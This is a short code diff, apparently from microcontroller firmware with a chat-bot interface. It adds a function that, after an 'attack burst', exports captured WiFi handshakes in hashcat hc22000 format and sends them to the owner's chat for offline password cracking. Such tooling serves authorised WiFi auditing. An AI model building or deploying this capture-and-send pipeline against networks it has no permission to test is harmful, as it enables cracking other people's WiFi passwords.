@@ -166,6 +166,19 @@ public:
   // ── Proactive send (called from .ino after applying a command) ────
   void sendMessage(const char* text) { _sendMessage(text); }
 
+  // ── Flush new WiFi captures to the owner as hashcat hc22000 ───────
+  // Called from loop() once the STA is back online after an attack burst.
+  void flushCaptures() {
+#if FEATURE_WIFI_AUDIT
+    if (_chatId == 0 || !wifiAudit) return;
+    String lines = wifiAudit->exportNewHc22000();
+    if (lines.length() == 0) return;
+    String msg = "\xF0\x9F\x90\xBE Handshakes (hc22000) \xE2\x80\x94 crack on PC:\n";
+    msg += lines;
+    _sendMessage(msg.c_str());
+#endif
+  }
+
   // ── Runtime config setters ────────────────────────────────────────
   void setToken(const char* token) {
     strlcpy(_token, token, sizeof(_token));
